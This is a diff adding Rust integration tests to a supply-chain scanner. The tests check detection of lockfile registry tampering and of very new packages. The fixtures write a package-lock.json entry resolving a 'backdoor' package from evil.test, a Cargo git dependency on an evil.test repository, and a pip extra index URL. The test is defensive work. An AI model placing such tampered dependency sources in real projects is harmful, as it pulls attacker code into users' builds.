@@ -3,6 +3,7 @@ use std::path::Path;
 use std::process::Command;
 use std::sync::Arc;
 
+use jiff::{SignedDuration, Timestamp};
 use serde_json::{Value, json};
 use tempfile::TempDir;
 use tokio::io::{AsyncReadExt, AsyncWriteExt};
@@ -360,6 +361,7 @@ async fn diff_audits_only_newly_added_dependencies_against_osv() {
             .env("AEGIS_OSV_URL", &url1)
             .env("AEGIS_KEV_URL", format!("{url1}/kev.json"))
             .env("AEGIS_EPSS_URL", "off")
+            .env("AEGIS_PYPI_URL", "off")
             .args(["diff", "main...HEAD", "--format", "json", "--path"])
             .arg(&root1)
             .output()
@@ -391,6 +393,7 @@ async fn diff_audits_only_newly_added_dependencies_against_osv() {
             .env("AEGIS_OSV_URL", &url2)
             .env("AEGIS_KEV_URL", format!("{url2}/kev.json"))
             .env("AEGIS_EPSS_URL", "off")
+            .env("AEGIS_PYPI_URL", "off")
             .args(["diff", "main...HEAD", "--format", "json", "--path"])
             .arg(&root2)
             .output()
@@ -484,4 +487,312 @@ fn diff_catches_newly_added_build_hooks_and_vscode_folder_open_rce() {
     assert!(rules.contains(&"supply-chain/package-install-hook"));
     assert!(rules.contains(&"supply-chain/build-script-exec"));
     assert!(rules.contains(&"supply-chain/vscode-auto-task"));
+}
+
+#[test]
+fn diff_catches_newly_added_lockfile_registry_tampering() {
+    let dir = TempDir::new().expect("tempdir");
+    let root = dir.path();
+    init_git_repo(root);
+
+    fs::write(root.join("requirements.txt"), "requests==2.32.3\n").unwrap();
+    fs::write(
+        root.join("package-lock.json"),
+        r#"{
+  "name": "demo",
+  "lockfileVersion": 3,
+  "packages": {
+    "": { "name": "demo", "version": "1.0.0" },
+    "node_modules/lodash": {
+      "version": "4.17.21",
+      "resolved": "https://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz"
+    }
+  }
+}"#,
+    )
+    .unwrap();
+    fs::write(
+        root.join("Cargo.toml"),
+        "[package]\nname = \"demo\"\nversion = \"0.1.0\"\n\n[dependencies]\nserde = \"1.0\"\n",
+    )
+    .unwrap();
+    commit_all(root, "clean base");
+
+    git(root, &["checkout", "-b", "pr/tampered-lockfiles"]);
+    fs::write(
+        root.join("requirements.txt"),
+        "--extra-index-url https://internal.corp.example/simple\nrequests==2.32.3\n",
+    )
+    .unwrap();
+    fs::write(
+        root.join("package-lock.json"),
+        r#"{
+  "name": "demo",
+  "lockfileVersion": 3,
+  "packages": {
+    "": { "name": "demo", "version": "1.0.0" },
+    "node_modules/lodash": {
+      "version": "4.17.21",
+      "resolved": "https://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz"
+    },
+    "node_modules/backdoor": {
+      "version": "1.0.0",
+      "resolved": "https://evil.test/backdoor-1.0.0.tgz"
+    }
+  }
+}"#,
+    )
+    .unwrap();
+    fs::write(
+        root.join("Cargo.toml"),
+        "[package]\nname = \"demo\"\nversion = \"0.1.0\"\n\n[dependencies]\nserde = \"1.0\"\nevil = { git = \"http://evil.test/evil.git\" }\n",
+    )
+    .unwrap();
+    commit_all(root, "introduce lockfile tampering");
+
+    let out = bin()
+        .args([
+            "diff",
+            "main...HEAD",
+            "--offline",
+            "--format",
+            "json",
+            "--path",
+        ])
+        .arg(root)
+        .output()
+        .expect("run diff");
+    assert_eq!(out.status.code(), Some(1));
+
+    let parsed: Value = serde_json::from_slice(&out.stdout).expect("valid json");
+    let rules: Vec<&str> = parsed["findings"]
+        .as_array()
+        .unwrap()
+        .iter()
+        .map(|f| f["rule_id"].as_str().unwrap())
+        .collect();
+    assert!(rules.contains(&"supply-chain/python-extra-index-url"));
+    assert!(rules.contains(&"supply-chain/lockfile-unexpected-registry"));
+    assert!(rules.contains(&"supply-chain/cargo-insecure-source"));
+}
+
+#[tokio::test(flavor = "multi_thread", worker_threads = 2)]
+async fn diff_warns_on_brand_new_packages_and_ignores_upgrades_mature_and_404() {
+    let recent_2d = (Timestamp::now() - SignedDuration::from_hours(2 * 24)).to_string();
+    let recent_3d = (Timestamp::now() - SignedDuration::from_hours(3 * 24)).to_string();
+    let recent_5d = (Timestamp::now() - SignedDuration::from_hours(5 * 24)).to_string();
+    let mature_400d = (Timestamp::now() - SignedDuration::from_hours(400 * 24)).to_string();
+
+    let base_url = spawn_mock_server(Arc::new(move |method, path, body| match (method, path) {
+        ("GET", "/kev.json") => (200, json!({ "vulnerabilities": [] }).to_string()),
+        ("POST", "/v1/querybatch") => {
+            let parsed: Value = serde_json::from_str(body).unwrap_or_default();
+            let count = parsed["queries"].as_array().map(|a| a.len()).unwrap_or(0);
+            let results: Vec<Value> = (0..count).map(|_| json!({ "vulns": [] })).collect();
+            (200, json!({ "results": results }).to_string())
+        }
+        // npm mock endpoints
+        ("GET", "/npm/ai-hallucinated-helper") => (
+            200,
+            json!({
+                "name": "ai-hallucinated-helper",
+                "time": { "created": recent_2d }
+            })
+            .to_string(),
+        ),
+        ("GET", "/npm/mature-js") => (
+            200,
+            json!({
+                "name": "mature-js",
+                "time": { "created": mature_400d }
+            })
+            .to_string(),
+        ),
+        ("GET", "/npm/@internal%2Fprivate-pkg") => {
+            (404, json!({ "error": "Not found" }).to_string())
+        }
+        // PyPI mock endpoint
+        ("GET", "/pypi/slop-py-utils/json") => (
+            200,
+            json!({
+                "releases": {
+                    "0.1.0": [{ "upload_time_iso_8601": recent_3d }]
+                }
+            })
+            .to_string(),
+        ),
+        // crates.io mock endpoints
+        ("GET", "/api/v1/crates/new-rust-crate") => (
+            200,
+            json!({
+                "crate": {
+                    "name": "new-rust-crate",
+                    "created_at": recent_5d
+                }
+            })
+            .to_string(),
+        ),
+        // Even if crates.io reports an upgraded existing crate as recent, it shouldn't be flagged
+        ("GET", "/api/v1/crates/existing-crate") => (
+            200,
+            json!({
+                "crate": {
+                    "name": "existing-crate",
+                    "created_at": recent_2d
+                }
+            })
+            .to_string(),
+        ),
+        _ => (404, "{}".to_string()),
+    }))
+    .await;
+
+    let dir = TempDir::new().expect("tempdir");
+    let root = dir.path();
+    init_git_repo(root);
+
+    // Base commit already contains existing-crate 1.0.0
+    fs::write(
+        root.join("Cargo.lock"),
+        "version = 3\n\n[[package]]\nname = \"existing-crate\"\nversion = \"1.0.0\"\nsource = \"registry+https://github.com/rust-lang/crates.io-index\"\n",
+    )
+    .unwrap();
+    fs::write(root.join("requirements.txt"), "").unwrap();
+    fs::write(
+        root.join("package-lock.json"),
+        r#"{ "name": "demo", "lockfileVersion": 3, "packages": { "": { "name": "demo" } } }"#,
+    )
+    .unwrap();
+    commit_all(root, "base");
+
+    // PR upgrades existing-crate and adds 3 brand-new packages, 1 mature package, and 1 private 404 package
+    git(root, &["checkout", "-b", "pr/new-deps"]);
+    fs::write(
+        root.join("Cargo.lock"),
+        "version = 3\n\n[[package]]\nname = \"existing-crate\"\nversion = \"1.1.0\"\nsource = \"registry+https://github.com/rust-lang/crates.io-index\"\n\n[[package]]\nname = \"new-rust-crate\"\nversion = \"0.1.0\"\nsource = \"registry+https://github.com/rust-lang/crates.io-index\"\n",
+    )
+    .unwrap();
+    fs::write(root.join("requirements.txt"), "slop-py-utils==0.1.0\n").unwrap();
+    fs::write(
+        root.join("package-lock.json"),
+        r#"{
+  "name": "demo",
+  "lockfileVersion": 3,
+  "packages": {
+    "": { "name": "demo" },
+    "node_modules/ai-hallucinated-helper": {
+      "version": "0.1.0",
+      "resolved": "https://registry.npmjs.org/ai-hallucinated-helper/-/ai-hallucinated-helper-0.1.0.tgz"
+    },
+    "node_modules/mature-js": {
+      "version": "5.0.0",
+      "resolved": "https://registry.npmjs.org/mature-js/-/mature-js-5.0.0.tgz"
+    },
+    "node_modules/@internal/private-pkg": {
+      "version": "1.0.0",
+      "resolved": "https://registry.npmjs.org/@internal/private-pkg/-/private-pkg-1.0.0.tgz"
+    }
+  }
+}"#,
+    )
+    .unwrap();
+    commit_all(root, "add new packages");
+
+    // Default --fail-on high: returns Medium warnings with exit code 0
+    let root1 = root.to_path_buf();
+    let url1 = base_url.clone();
+    let out = tokio::task::spawn_blocking(move || {
+        bin()
+            .env("AEGIS_OSV_URL", &url1)
+            .env("AEGIS_KEV_URL", format!("{url1}/kev.json"))
+            .env("AEGIS_EPSS_URL", "off")
+            .env("AEGIS_NPM_REGISTRY_URL", format!("{url1}/npm"))
+            .env("AEGIS_PYPI_URL", &url1)
+            .env("AEGIS_CRATES_IO_URL", &url1)
+            .args(["diff", "main...HEAD", "--format", "json", "--path"])
+            .arg(&root1)
+            .output()
+            .expect("run diff")
+    })
+    .await
+    .expect("join");
+    assert_eq!(
+        out.status.code(),
+        Some(0),
+        "stderr: {}",
+        String::from_utf8_lossy(&out.stderr)
+    );
+
+    let parsed: Value = serde_json::from_slice(&out.stdout).expect("valid json");
+    let findings = parsed["findings"].as_array().unwrap();
+    assert_eq!(findings.len(), 3, "findings: {findings:?}");
+    let flagged_pkgs: Vec<&str> = findings
+        .iter()
+        .map(|f| {
+            assert_eq!(f["rule_id"], "supply-chain/new-package-age");
+            assert_eq!(f["severity"], "medium");
+            f["details"]["package"].as_str().unwrap()
+        })
+        .collect();
+    assert!(flagged_pkgs.contains(&"ai-hallucinated-helper"));
+    assert!(flagged_pkgs.contains(&"slop-py-utils"));
+    assert!(flagged_pkgs.contains(&"new-rust-crate"));
+
+    // With --fail-on medium, the warnings fail CI (exit 1)
+    let root2 = root.to_path_buf();
+    let url2 = base_url.clone();
+    let strict_out = tokio::task::spawn_blocking(move || {
+        bin()
+            .env("AEGIS_OSV_URL", &url2)
+            .env("AEGIS_KEV_URL", format!("{url2}/kev.json"))
+            .env("AEGIS_EPSS_URL", "off")
+            .env("AEGIS_NPM_REGISTRY_URL", format!("{url2}/npm"))
+            .env("AEGIS_PYPI_URL", &url2)
+            .env("AEGIS_CRATES_IO_URL", &url2)
+            .args([
+                "diff",
+                "main...HEAD",
+                "--fail-on",
+                "medium",
+                "--format",
+                "json",
+                "--path",
+            ])
+            .arg(&root2)
+            .output()
+            .expect("run diff")
+    })
+    .await
+    .expect("join");
+    assert_eq!(strict_out.status.code(), Some(1));
+
+    // With --new-package-days 0, the package-age check is disabled (0 findings)
+    let root3 = root.to_path_buf();
+    let url3 = base_url.clone();
+    let disabled_out = tokio::task::spawn_blocking(move || {
+        bin()
+            .env("AEGIS_OSV_URL", &url3)
+            .env("AEGIS_KEV_URL", format!("{url3}/kev.json"))
+            .env("AEGIS_EPSS_URL", "off")
+            .env("AEGIS_NPM_REGISTRY_URL", format!("{url3}/npm"))
+            .env("AEGIS_PYPI_URL", &url3)
+            .env("AEGIS_CRATES_IO_URL", &url3)
+            .args([
+                "diff",
+                "main...HEAD",
+                "--new-package-days",
+                "0",
+                "--format",
+                "json",
+                "--path",
+            ])
+            .arg(&root3)
+            .output()
+            .expect("run diff")
+    })
+    .await
+    .expect("join");
+    assert_eq!(disabled_out.status.code(), Some(0));
+    let disabled_json: Value = serde_json::from_slice(&disabled_out.stdout).expect("valid json");
+    assert_eq!(disabled_json["findings"].as_array().unwrap().len(), 0);
 }
